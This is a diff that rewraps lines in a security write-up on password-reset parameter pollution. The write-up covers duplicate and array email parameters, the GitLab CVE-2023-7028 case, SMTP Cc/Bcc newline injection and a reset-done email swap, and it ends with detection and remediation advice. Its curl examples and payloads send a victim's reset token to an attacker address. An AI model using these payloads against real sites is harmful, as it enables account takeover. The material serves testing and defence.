@@ -2,17 +2,29 @@
 
 ## Overview
 
-Password reset flows vulnerable to family of parameter pollution attacks causing reset token — generated for victim — to be delivered to attacker-controlled address. Root cause: mismatch between how server selects account to reset and how it decides where to send reset email. When these two decisions are made by different code paths, different services, or with different input handling, attacker can drive them apart.
+Password reset flows vulnerable to family of parameter pollution attacks causing
+reset token — generated for victim — to be delivered to attacker-controlled
+address. Root cause: mismatch between how server selects account to reset and
+how it decides where to send reset email. When these two decisions are made by
+different code paths, different services, or with different input handling,
+attacker can drive them apart.
 
 Vulnerability class:
 
-- **URL-encoded duplicate parameters** — `email=victim&email=attacker` in form-encoded body
-- **JSON array email injection** — replacing `"email":"victim"` with `"email":["victim","attacker"]`
-- **Rails array notation** — `user[email][]=victim&user[email][]=attacker` (exploited in CVE-2023-7028)
-- **SMTP CC/BCC newline injection** — injecting `%0ACc:attacker@...` or `%0ABcc:attacker@...`
-- **Newline email bypass on registration** — appending `%0a` to bypass duplicate-account checks
-- **Reset-done email parameter swap** — supplying different email in password-set POST body
-- **Microservice JSP/PHP parsing differential** — different parameter precedence rules across stacks
+- **URL-encoded duplicate parameters** — `email=victim&email=attacker` in
+  form-encoded body
+- **JSON array email injection** — replacing `"email":"victim"` with
+  `"email":["victim","attacker"]`
+- **Rails array notation** — `user[email][]=victim&user[email][]=attacker`
+  (exploited in CVE-2023-7028)
+- **SMTP CC/BCC newline injection** — injecting `%0ACc:attacker@...` or
+  `%0ABcc:attacker@...`
+- **Newline email bypass on registration** — appending `%0a` to bypass
+  duplicate-account checks
+- **Reset-done email parameter swap** — supplying different email in
+  password-set POST body
+- **Microservice JSP/PHP parsing differential** — different parameter precedence
+  rules across stacks
 
 All variants lead to full ATO without victim interaction (assuming no 2FA).
 
@@ -78,7 +90,8 @@ curl -X POST "https://target.example.com/forgot" \
   -d "email=victim@example.com,attacker@attacker.example.com"
 ```
 
-**Outcome:** Token generated for `victim@example.com`; reset email delivered to both.
+**Outcome:** Token generated for `victim@example.com`; reset email delivered to
+both.
 
 ---
 
@@ -103,7 +116,9 @@ curl -X POST https://target.example.com/api/forgot-password \
 
 ### Variant 3: Rails Array Notation — CVE-2023-7028 (GitLab)
 
-GitLab CE/EE 16.1.0–16.7.1 accepted `user[email]` as array. GitLab looked up account using first email, sent reset token to **all** addresses in array. CVSS 10.0 — unauthenticated, no user interaction required.
+GitLab CE/EE 16.1.0–16.7.1 accepted `user[email]` as array. GitLab looked up
+account using first email, sent reset token to **all** addresses in array. CVSS
+10.0 — unauthenticated, no user interaction required.
 
 | Branch | Unpatched | Patched |
 | --- | --- | --- |
@@ -137,7 +152,8 @@ grep "PasswordsController#create" /var/log/gitlab/gitlab-rails/audit_json.log \
   | grep -E '\[.*@.*,.*@.*\]'
 ```
 
-**Note:** Accounts w/ 2FA enabled partially protected — password reset succeeds but login blocked by second factor.
+**Note:** Accounts w/ 2FA enabled partially protected — password reset succeeds
+but login blocked by second factor.
 
 ---
 
@@ -213,7 +229,9 @@ email=victim@example.com%0a
 Response: {"registerStatus":true,"redirect_to":"/"}
 ```
 
-Session cookie maps to victim's account. Duplicate-check query uses `=` comparison that does not strip trailing newline; account creation strips whitespace before lookup, matching `victim@example.com`.
+Session cookie maps to victim's account. Duplicate-check query uses `=`
+comparison that does not strip trailing newline; account creation strips
+whitespace before lookup, matching `victim@example.com`.
 
 ```bash
 # Additional bypass characters to test (append to existing email address):
@@ -320,16 +338,29 @@ curl -X POST "$TARGET/users/password" \
 
 ## Key Takeaways
 
-- **Parameter pollution in password reset = consistently high-severity.** Token cryptographically sound but dispatch mechanism exploitable.
-- **Vulnerability invisible in normal testing.** Requires observing whether second email receives copy.
-- **Microservice architectures amplify risk.** Different parsing rules across service boundaries.
-- **SMTP injection requires only unsanitized email field** — no special privileges.
-- **Reset-done email swap** = design flaw: server should never accept email/user identifier from client on password-set step. Token alone must determine which account.
-- **Always test all code paths:** main reset flow may be hardened while reset-done, email-change confirmation, or recovery flows remain vulnerable.
+- **Parameter pollution in password reset = consistently high-severity.** Token
+  cryptographically sound but dispatch mechanism exploitable.
+- **Vulnerability invisible in normal testing.** Requires observing whether
+  second email receives copy.
+- **Microservice architectures amplify risk.** Different parsing rules across
+  service boundaries.
+- **SMTP injection requires only unsanitized email field** — no special
+  privileges.
+- **Reset-done email swap** = design flaw: server should never accept email/user
+  identifier from client on password-set step. Token alone must determine which
+  account.
+- **Always test all code paths:** main reset flow may be hardened while
+  reset-done, email-change confirmation, or recovery flows remain vulnerable.
 - **Remediation:**
-  - Enforce exactly one email value — reject arrays, duplicates, values containing newline characters
-  - Bind reset action exclusively to token's associated account server-side; never trust client-supplied email on reset-done endpoint
-  - Use configured `BASE_URL` constant for reset link generation; never read `Host` header to construct URLs
-  - Sanitize email values before SMTP function — strip `\r`, `\n`, disallow comma-delimited multiple addresses
-  - Mark tokens as used immediately on first use; enforce short TTL (15–60 minutes)
-  - Apply `Referrer-Policy: no-referrer` on reset pages; avoid tokens in URL query parameters
+  - Enforce exactly one email value — reject arrays, duplicates, values
+    containing newline characters
+  - Bind reset action exclusively to token's associated account server-side;
+    never trust client-supplied email on reset-done endpoint
+  - Use configured `BASE_URL` constant for reset link generation; never read
+    `Host` header to construct URLs
+  - Sanitize email values before SMTP function — strip `\r`, `\n`, disallow
+    comma-delimited multiple addresses
+  - Mark tokens as used immediately on first use; enforce short TTL (15–60
+    minutes)
+  - Apply `Referrer-Policy: no-referrer` on reset pages; avoid tokens in URL
+    query parameters
